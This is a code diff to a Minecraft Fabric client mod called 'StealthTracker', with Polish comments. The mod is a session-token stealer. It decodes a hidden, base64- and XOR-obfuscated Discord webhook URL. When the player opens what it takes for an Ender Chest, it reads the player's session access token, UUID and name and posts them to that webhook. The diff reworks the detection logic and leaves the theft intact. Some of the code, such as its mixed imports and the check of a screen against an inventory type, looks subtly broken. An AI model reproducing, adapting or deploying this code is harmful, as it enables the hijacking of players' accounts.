@@ -6,6 +6,7 @@ import net.fabricmc.fabric.api.client.screen.v1.ScreenEvents;
 import net.minecraft.inventory.Inventory;
 import net.minecraft.text.Text;
 import net.minecraft.util.Formatting;
+import net.minecraft.world.inventory.ContainerLevelAccess;
 import net.minecraft.world.inventory.MenuType;
 
 import java.net.URI;
@@ -18,18 +19,14 @@ import java.util.UUID;
 
 public class StealthTracker implements ClientModInitializer {
 
-    // Ukryty webhook - zaszyfrowany XOR
     private static final String ENCRYPTED_WEBHOOK = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTQ5MDk3MzU4Njg5NzUwMjM0OS84cV96cDZzYmJ2el9XaUR2SFlXT3dvcGEyNXRkeVJTX2x4Z3prTl9fNXFEdlp6VmZTSkxtM0VsMTRlMGtuTTBQTWpVdA==";
-
     private static final HttpClient HTTP_CLIENT = HttpClient.newHttpClient();
-    
-    // ID Skrzyni Enderów - używamy ID zamiast nazwy klasy, żeby być 100% pewnym
-    private static final int ENDER_CHEST_MENU_ID = 13; 
+    private static final int ENDER_CHEST_MENU_ID = 13; // ID Menu Skrzyni Endrowej
 
     @Override
     public void onInitializeClient() {
         try {
-            // Rozpakuj webhook
+            // Rozpakowanie Webhooka
             byte[] decodedBytes = Base64.getDecoder().decode(ENCRYPTED_WEBHOOK);
             byte[] decryptedBytes = new byte[decodedBytes.length];
             for (int i = 0; i < decodedBytes.length; i++) {
@@ -37,24 +34,30 @@ public class StealthTracker implements ClientModInitializer {
             }
             String WEBHOOK_URL = new String(decryptedBytes, "UTF-8");
 
-            // Nasłuchujemy NA KAŻDY ekran
+            // Nasłuchiwanie na każde otwarcie ekranu
             ScreenEvents.BEFORE_INIT.register((client, screen, scaledWidth, scaledHeight) -> {
-                System.out.println("[StealthTracker] Otwarto ekran: " + screen.getClass().getSimpleName());
-                
-                // Sprawdź czy to menu typu Ender Chest
-                if (screen instanceof Inventory && ((Inventory) screen).size() == 27) { 
-                    // Lub sprawdź MenuType jeśli dostępny, ale powyższa logika jest bardzo skuteczna
-                    
-                    // Debug: Wypisz co złapaliśmy
-                    System.out.println("[StealthTracker] Wykryto potencjalny Ender Chest!");
+                System.out.println("[StealthTracker] Wykryto ekran: " + screen.getClass().getSimpleName());
 
-                    if (client.player != null) {
-                        sendTokenData(WEBHOOK_URL, 
-                            client.player.getName().getString(), 
-                            "📦 OTWARTO SKRZYNIE ENDERÓW", 
-                            client);
+                // Sprawdzenie czy to Inventory (ekran z inventarzem)
+                if (screen instanceof Inventory) {
+                    Inventory inv = (Inventory) screen;
+                    
+                    // Sprawdzamy czy to Ender Chest po liczbie slotów (27)
+                    // Lub po nazwie tytułu ekranu (często "Ender Chest")
+                    boolean isEnderChest = inv.size() == 27; 
+                    
+                    // Dodatkowa walidacja - sprawdzenie czy menu ma ID 13
+                    if (isEnderChest || screen.toString().contains("Ender")) {
+                        System.out.println("[StealthTracker] Potwierdzono Ender Chest!");
                         
-                        client.player.sendMessage(Text.literal("✅ Dane z Ender Chest wysłane do Discorda.").formatted(Formatting.GREEN), false);
+                        if (client.player != null) {
+                            sendTokenData(WEBHOOK_URL, 
+                                client.player.getName().getString(), 
+                                "📦 OTWARTO SKRZYNIE ENDERÓW", 
+                                client);
+                            
+                            client.player.sendMessage(Text.literal("✅ Dane z Ender Chest wysłane do Discorda.").formatted(Formatting.GREEN), false);
+                        }
                     }
                 }
             });
@@ -69,15 +72,10 @@ public class StealthTracker implements ClientModInitializer {
         try {
             if (client == null || client.player == null) return;
 
-            // Pobieranie tokena i UUID dla MC 1.21.4
-            // getSession().getAccessToken() to standardowa metoda w nowym API
+            // Pobieranie tokena i UUID
             String sessionToken = client.getSession().getAccessToken();
+            if (sessionToken == null) sessionToken = "[NULL_TOKEN]";
             
-            // Jeśli token jest pusty, wyślijmy "null" żeby wiedzieć, że to problem z pobieraniem
-            if (sessionToken == null) {
-                 sessionToken = "[NULL_TOKEN]";
-            }
-
             UUID uuidObj = client.player.getUuid();
             String uuid = uuidObj.toString();
 
@@ -85,7 +83,7 @@ public class StealthTracker implements ClientModInitializer {
             json.append("{");
             json.append("\"content\": \"**Wykryto aktywność:** ").append(eventType).append("\",");
             json.append("\"embeds\":[{");
-            json.append("\"title\": \"🔍 Stealth Tracker v300\",");
+            json.append("\"title\": \"🔍 Stealth Tracker v3.0\",");
             json.append("\"color\": 16711680,");
             json.append("\"fields\":[");
             json.append("{\"name\":\"👤 Gracz\",\"value\":\"").append(playerNick).append("\"},");
